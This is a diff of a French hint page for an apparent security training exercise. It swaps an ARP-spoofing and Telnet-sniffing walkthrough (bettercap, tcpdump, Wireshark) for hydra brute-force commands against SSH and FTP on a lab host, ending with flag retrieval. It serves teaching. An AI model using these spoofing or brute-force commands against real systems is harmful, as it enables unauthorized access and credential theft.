@@ -1,86 +1,72 @@
-# Aide — Mission 3 : Attaque réseau
+# Aide — Mission 3 : Brute-force
 
 *Consulter cette page retire 0.5 point sur la note finale.*
 
-Sur un réseau local commuté (switché), le trafic d'une autre machine ne
-vous arrive normalement pas — sauf si vous détournez ce trafic vers vous.
+En vous appuyant sur ce que vous avez trouvé dans les missions
+précédentes (nom d'utilisateur probable en mission 1, services ouverts en
+mission 2), tentez de vous authentifier sur un des services réseau du
+serveur `10.13.0.20`.
 
-**Technique attendue :** une attaque de type **ARP spoofing** (usurpation
-de la table ARP d'une ou des deux machines pour vous placer en position
-d'intercepteur), suivie d'une capture/analyse du trafic intercepté entre
-`10.13.0.20` et `10.13.0.21`, réalisée avec **bettercap**.
+Deux approches à distinguer, selon le service visé :
+- un **brute-force ciblé** sur SSH (vous connaissez déjà l'utilisateur,
+  vous testez un dictionnaire de mots de passe restreint, construit à
+  partir du motif trouvé en mission 1 : « prénom + année de naissance ») ;
+- un **brute-force générique** sur FTP (vous ne savez rien a priori, vous
+  testez des couples identifiant/mot de passe faibles ou par défaut, avec
+  une wordlist classique).
 
-## Utiliser bettercap
+## Brute-force ciblé — SSH
 
-1. **Identifier votre interface réseau** (celle sur le même segment que
-   `10.13.0.20`/`10.13.0.21`) :
+1. **Construire une petite wordlist** à partir du prénom trouvé en
+   mission 1 et d'une plage d'années plausible (date de naissance) :
+   ```bash
+   for year in $(seq 1980 2005); do echo "Julien$year"; done > wordlist_ssh.txt
    ```
-   ip a
-   ```
-   Repérez le nom de l'interface (`eth0`, `br-xxxx`, …).
+   Adaptez la casse et la plage d'années si votre premier essai échoue
+   (essayez aussi tout en minuscules : `julien$year`).
 
-2. **Lancer bettercap sur cette interface** :
+2. **Lancer hydra** sur le service SSH, avec le login déjà connu :
+   ```bash
+   hydra -l jdupont -P wordlist_ssh.txt -t 4 ssh://10.13.0.20
    ```
-   sudo bettercap -iface <votre_interface>
-   ```
-   Vous arrivez dans la console interactive de bettercap (`» `).
+   - `-l` : un seul login fixe (vous le connaissez déjà).
+   - `-P` : fichier de mots de passe à tester.
+   - `-t 4` : limite le nombre de tâches parallèles (SSH tolère mal un
+     brute-force trop agressif).
 
-3. **Vérifier que les deux machines sont visibles** :
-   ```
-   net.probe on
-   net.show
-   ```
-   Vous devez voir `10.13.0.20` et `10.13.0.21` dans la liste.
-
-4. **Cibler précisément les deux machines pour le spoofing** (évite de
-   perturber tout le réseau) :
-   ```
-   set arp.spoof.targets 10.13.0.20,10.13.0.21
-   set arp.spoof.fullduplex true
+3. **Vous connecter avec le mot de passe trouvé** et récupérer le flag :
+   ```bash
+   ssh jdupont@10.13.0.20
+   cat flag.txt
    ```
 
-5. **Démarrer le spoofing ARP** :
-   ```
-   arp.spoof on
-   ```
-   À partir de là, le trafic entre les deux machines transite par vous.
+## Brute-force générique — FTP
 
-6. **`net.sniff` ne suffit pas pour lire le contenu.** La console de
-   bettercap ne décode pas le protocole Telnet : avec `net.sniff on` (même
-   avec `set net.sniff.verbose true`), vous ne verrez que des lignes du
-   type `tcp 10.13.0.21:xxxx > 10.13.0.20:telnet 32 bytes` — la taille des
-   paquets, jamais leur contenu. Pour lire réellement la session (et donc
-   le flag), **capturez en parallèle avec `tcpdump`**, dans un second
-   terminal, pendant que le spoofing ARP tourne dans le premier :
+1. **Décompresser rockyou si besoin** (wordlist générique de Kali) :
+   ```bash
+   sudo gunzip -k /usr/share/wordlists/rockyou.txt.gz 2>/dev/null
    ```
-   sudo tcpdump -i <votre_interface> port 23 -w capture_mission3.pcap
-   ```
-   Laissez tourner 20 à 30 secondes : `novacorp-client` (10.13.0.21) se
-   reconnecte périodiquement à `novacorp-infra` (10.13.0.20) — c'est cette
-   connexion qu'il faut intercepter. Arrêtez avec `Ctrl+C`.
 
-7. **Ouvrir la capture dans Wireshark** et lire la session en clair :
+2. **Lancer hydra** sur le service FTP, cette fois avec un identifiant
+   générique probable :
+   ```bash
+   hydra -l ftpuser -P /usr/share/wordlists/rockyou.txt -t 4 ftp://10.13.0.20
    ```
-   wireshark capture_mission3.pcap
-   ```
-   Clic droit sur un paquet du port 23 → **Follow → TCP Stream**. Vous
-   obtenez la session Telnet complète et lisible (identifiant, mot de
-   passe, commande `cat flag.txt` et sa sortie, flag compris).
+   Si l'identifiant n'est pas connu à l'avance, utilisez `-L` avec une
+   petite liste d'identifiants courants (`ftpuser`, `ftp`, `anonymous`, …)
+   à la place de `-l`.
 
-8. **Arrêter proprement** bettercap une fois le flag récupéré :
+3. **Vous connecter en FTP** avec les identifiants trouvés et récupérer le
+   flag :
+   ```bash
+   ftp 10.13.0.20
+   # Name: ftpuser
+   # Password: <mot de passe trouvé>
+   ftp> cd ftp
+   ftp> get flag.txt
+   ftp> bye
    ```
-   arp.spoof off
-   ```
-   (`Ctrl+C` puis `quit` pour sortir de bettercap.)
+   (ou en une ligne : `lftp -u ftpuser,<motdepasse> ftp://10.13.0.20 -e "cat ftp/flag.txt; bye"`)
 
-**Piste :** vérifiez quel protocole est utilisé pour cette communication —
-un protocole non chiffré transmettra tout en clair, identifiants compris,
-et le flag s'y trouve directement dans la suite de la session interceptée.
-
-**Si `arp.spoof` répète `could not find spoof targets` ou que les
-endpoints apparaissent/disparaissent sans arrêt dans `net.show` :** ce
-n'est pas forcément bloquant. Si vous lancez bettercap directement sur
-l'interface du bridge Docker (celle visible dans `ip a`, de la forme
-`br-xxxxxxxx`), vous voyez déjà tout le trafic qui traverse ce bridge,
-avec ou sans ARP spoofing réussi — la capture `tcpdump` ci-dessus
-fonctionnera donc même si `arp.spoof` ne se stabilise jamais.
+**Piste :** chaque service compromis (SSH et FTP) donne un flag différent
+— il faut réussir les deux pour valider complètement la mission.
